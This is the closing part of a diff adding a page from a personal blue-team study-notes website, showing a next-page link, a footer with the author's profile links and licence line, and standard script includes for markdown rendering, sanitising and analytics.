+        <a class="next" href="notes/sec450/understanding-http/"><small>Next</small>Understanding HTTP</a>
+      </nav>
+    </article>
+  </main>
+
+  <footer class="foot">
+    <div class="foot-in">
+      <div class="foot-brand">
+        <a class="foot-logo" href="./"><img src="assets/logo.svg" alt="" width="28" height="28"><b>Blue Team Notes</b></a>
+        <p>Documenting everything I learn in blue team, so others can learn it faster.</p>
+      </div>
+      <nav class="foot-links" aria-label="Footer">
+        <p>Explore</p>
+        <a href="?courses">Courses</a>
+        <a href="?new">What's new</a>
+        <a href="?interview">Interview Questions</a>
+        <a href="?whoami">About the author</a>
+      </nav>
+      <nav class="foot-links" aria-label="Elsewhere">
+        <p>Elsewhere</p>
+        <a href="https://www.linkedin.com/in/bn-yasser/" target="_blank" rel="noopener">LinkedIn</a>
+        <a href="https://github.com/ammaryasser28" target="_blank" rel="noopener">GitHub</a>
+        <a href="assets/Amr_Yasser_SOC_Analyst_CV.pdf" target="_blank" rel="noopener">CV (PDF)</a>
+      </nav>
+    </div>
+    <p class="foot-legal">© <span data-year>2026</span> Bn Yasser · The notes are licensed under <a href="https://creativecommons.org/licenses/by-nc/4.0/" target="_blank" rel="license noopener">CC BY-NC 4.0</a>: share and adapt them with credit, not for commercial use.</p>
+  </footer>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/marked@4.3.0/marked.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/dompurify@3.1.6/dist/purify.min.js"></script>
+<script data-goatcounter="https://bnyasser.goatcounter.com/count" data-goatcounter-settings='{"no_onload": true}' async src="//gc.zgo.at/count.js"></script>
+<script src="assets/visuals.min.js?v=1b2f9acf02"></script>
+<script src="assets/app.min.js?v=1b2f9acf02"></script>
+</body>
+</html>
